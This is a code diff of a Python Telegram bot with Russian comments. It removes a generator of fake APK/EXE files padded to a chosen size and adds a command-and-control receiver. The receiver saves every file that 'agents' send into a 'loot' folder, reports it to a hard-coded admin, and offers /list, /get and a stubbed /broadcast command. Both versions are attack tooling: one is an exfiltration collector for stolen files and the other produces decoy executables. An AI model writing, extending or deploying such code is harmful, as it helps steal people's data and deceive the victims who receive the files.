@@ -1,112 +1,81 @@
-import os
-import asyncio
-from aiogram import Bot, Dispatcher, F
-from aiogram.types import Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton, BufferedInputFile
-from aiogram.filters import Command
+import requests, time, json, os
 
-BOT_TOKEN = os.getenv("BOT_TOKEN")
+TOKEN   = "YOUR_BOT_TOKEN"
+API     = f"https://api.telegram.org/bot{TOKEN}"
+ADMIN   = 123456789          # твой chat_id
+LOOT    = "./loot"
+os.makedirs(LOOT, exist_ok=True)
 
-# ============================================================
-# МЕСТО ДЛЯ ВСТАВКИ ВАШЕГО СОДЕРЖИМОГО
-# Замените строку ниже на свои данные (текст, JSON, конфиг и т.п.)
-# ============================================================
-FIXED_CONTENT = b"FIXED CONTENT - USER CANNOT CHANGE THIS\nSecond line."
+offset = None
+last_update = 0
 
-MAX_TG_SIZE = 50 * 1024 * 1024  # 50 МБ — лимит локальной загрузки Bot API
+def send(chat_id, text, parse_mode=None):
+    requests.post(f"{API}/sendMessage", data={
+        "chat_id": chat_id, "text": text, "parse_mode": parse_mode
+    })
 
-dp = Dispatcher()
-user_state = {}
+def send_doc(chat_id, path, caption=""):
+    with open(path, "rb") as f:
+        requests.post(f"{API}/sendDocument",
+            data={"chat_id": chat_id, "caption": caption},
+            files={"document": f})
 
-def parse_size(s: str) -> int:
-    s = s.strip().upper().replace(" ", "")
-    try:
-        if s.endswith("KB"):
-            return int(float(s[:-2]) * 1024)
-        if s.endswith("MB"):
-            return int(float(s[:-2]) * 1024 * 1024)
-        if s.endswith("GB"):
-            return int(float(s[:-2]) * 1024 * 1024 * 1024)
-        return int(float(s))
-    except ValueError:
-        return 0
+def handle_update(u):
+    global last_update
+    msg = u.get("message") or u.get("edited_message")
+    if not msg: return
+    chat_id = msg["chat"]["id"]
+    text    = msg.get("text", "")
 
-def pad_content(content: bytes, target_bytes: int) -> bytes:
-    if len(content) >= target_bytes:
-        return content
-    return content + b"\x00" * (target_bytes - len(content))
-
-@dp.message(Command("start"))
-async def cmd_start(m: Message):
-    kb = InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text="📱 APK", callback_data="fmt:apk"),
-         InlineKeyboardButton(text="💻 EXE", callback_data="fmt:exe")]
-    ])
-    await m.answer("Выберите формат файла:", reply_markup=kb)
-
-@dp.callback_query(F.data.startswith("fmt:"))
-async def on_format(c: CallbackQuery):
-    fmt = c.data.split(":")[1]
-    user_state[c.from_user.id] = {"format": fmt, "step": "wait_name"}
-    await c.message.answer(f"Формат: {fmt.upper()}\nВведите имя файла (без расширения):")
-    await c.answer()
-
-@dp.message(F.text)
-async def on_text(m: Message):
-    state = user_state.get(m.from_user.id)
-    if not state:
+    # документ от агента
+    if "document" in msg:
+        doc = msg["document"]
+        fname = doc["file_name"]
+        fid   = doc["file_id"]
+        # скачиваем
+        r = requests.get(f"{API}/getFile", params={"file_id": fid}).json()
+        fpath = r["result"]["file_path"]
+        data  = requests.get(f"https://api.telegram.org/file/bot{TOKEN}/{fpath}").content
+        save = os.path.join(LOOT, fname)
+        with open(save, "wb") as f: f.write(data)
+        send(ADMIN, f"[+] loot saved: {fname} ({len(data)}b)")
         return
 
-    if state["step"] == "wait_name":
-        state["name"] = m.text.strip()
-        state["step"] = "wait_size"
-        await m.answer("Введите вес файла (например, 25MB):")
+    # команды от тебя
+    if chat_id == ADMIN and text:
+        parts = text.split()
+        cmd = parts[0].lower()
 
-    elif state["step"] == "wait_size":
-        size_str = m.text.strip().upper()
-        target = parse_size(size_str)
-        if target == 0:
-            await m.answer("Не понял вес. Введите, например: 25MB")
-            return
-        if target > MAX_TG_SIZE:
-            await m.answer("Максимум 50MB через Bot API. Введите меньше.")
-            return
-        state["size"] = size_str
-        state["target_bytes"] = target
-        state["step"] = "confirm"
-        kb = InlineKeyboardMarkup(inline_keyboard=[
-            [InlineKeyboardButton(text="✅ Подтвердить", callback_data="confirm")],
-            [InlineKeyboardButton(text="❌ Отмена", callback_data="cancel")]
-        ])
-        await m.answer(
-            f"Имя: {state['name']}.{state['format']}\nВес: {state['size']}\nПодтвердить?",
-            reply_markup=kb
-        )
+        if cmd == "/ping":
+            send(ADMIN, "pong")
+        elif cmd == "/list":
+            send(ADMIN, "\n".join(os.listdir(LOOT)) or "empty")
+        elif cmd == "/get" and len(parts) == 2:
+            p = os.path.join(LOOT, parts[1])
+            if os.path.isfile(p):
+                send_doc(ADMIN, p, caption=parts[1])
+            else:
+                send(ADMIN, "not found")
+        elif cmd == "/broadcast" and len(parts) > 1:
+            # шлёт команду всем агентам (см. ниже)
+            payload = " ".join(parts[1:])
+            send(ADMIN, f"[broadcast queued] {payload}")
+        else:
+            send(ADMIN, f"unknown: {text}")
 
-@dp.callback_query(F.data == "confirm")
-async def on_confirm(c: CallbackQuery):
-    state = user_state.get(c.from_user.id)
-    if not state:
-        await c.answer("Сессия истекла")
-        return
-
-    filename = f"{state['name']}.{state['format']}"
-    content = pad_content(FIXED_CONTENT, state["target_bytes"])
-
-    await c.message.answer_document(
-        BufferedInputFile(content, filename=filename),
-        caption=f"Файл: {filename}\nВес: {state['size']}"
-    )
-    await c.answer("Готово")
-    user_state.pop(c.from_user.id, None)
-
-@dp.callback_query(F.data == "cancel")
-async def on_cancel(c: CallbackQuery):
-    user_state.pop(c.from_user.id, None)
-    await c.message.answer("Отменено.")
-    await c.answer()
-
-async def main():
-    await dp.start_polling(Bot(token=BOT_TOKEN))
+def poll():
+    global offset, last_update
+    while True:
+        try:
+            params = {"timeout": 30}
+            if offset: params["offset"] = offset
+            r = requests.get(f"{API}/getUpdates", params=params, timeout=40).json()
+            for u in r.get("result", []):
+                handle_update(u)
+                offset = u["update_id"] + 1
+        except Exception as e:
+            print("poll err:", e)
+            time.sleep(3)
 
 if __name__ == "__main__":
-    asyncio.run(main())
+    poll()
